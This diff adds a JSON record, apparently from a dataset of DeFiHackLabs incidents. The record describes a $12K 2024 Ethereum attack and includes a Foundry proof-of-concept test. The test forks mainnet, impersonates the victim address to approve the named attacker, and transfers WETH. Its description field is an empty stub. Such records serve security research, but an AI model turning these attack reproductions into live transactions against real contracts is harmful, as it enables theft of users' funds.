@@ -1,0 +1,25 @@
+{
+  "id": "defihack_20240901_unverified56",
+  "slug": "unverified5697_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "unverified_5697",
+  "attack_date": "2024-09-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Vulnerable Contract Code :",
+  "poc_template": "// SPDX-License-Identifier: MIT\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"../interface.sol\";\n\n// @KeyInfo - Total Lost : $12K\n// Attacker : https://etherscan.io/address/0x0000daaee5fbc2d3fc5a5c0cb456d2c24e4f81de\n// Attack Contract : \n// Vulnerable Contract : \n// Attack Tx : https://app.blocksec.com/explorer/tx/eth/0x3f0dc68dc89fce3250b9d2de2611384b8af258e83f7a711f666917c5590d13d2\n\n// @Info\n// Vulnerable Contract Code :\n\n// @Analysis\n// Post-mortem : https://x.com/TenArmorAlert/status/1834432197375533433\n// Twitter Guy : https://x.com/TenArmorAlert/status/1834432197375533433\n// Hacking God : \n\naddress constant weth9 = 0xC02aaA39b223FE8D0A0e5C4F27eAD9083C756Cc2;\naddress constant attacker = 0x0000dAAee5FbC2d3fC5a5C0cB456d2c24e4F81dE;\naddress constant addr1 = 0x56974D5AF75B1eF96722052a57735187E9b91751;\naddress constant addr2 = 0x7c243E010E086cAaD737D47E5a40A59E8B79E92d;\n\n\ncontract ContractTest is Test {\n    function setUp() public {\n        vm.createSelectFork(\"mainnet\", 20738427);\n    }\n    \n    function testPoC() public {\n        emit log_named_decimal_uint(\"before attack: balance of attacker\", IERC20(weth9).balanceOf(attacker), 18);\n        vm.startPrank(addr2);\n        IWETH9(weth9).approve(attacker, type(uint256).max);\n        vm.stopPrank();\n        vm.startPrank(attacker, attacker);\n        IWETH9(weth9).transferFrom(addr2, attacker, 5049899842444876795);\n        emit log_named_decimal_uint(\"after attack: balance of attacker\", IERC20(weth9).balanceOf(attacker), 18);\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2024-09/unverified_5697_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://x.com/TenArmorAlert/status/1834432197375533433"
+    ]
+  }
+}
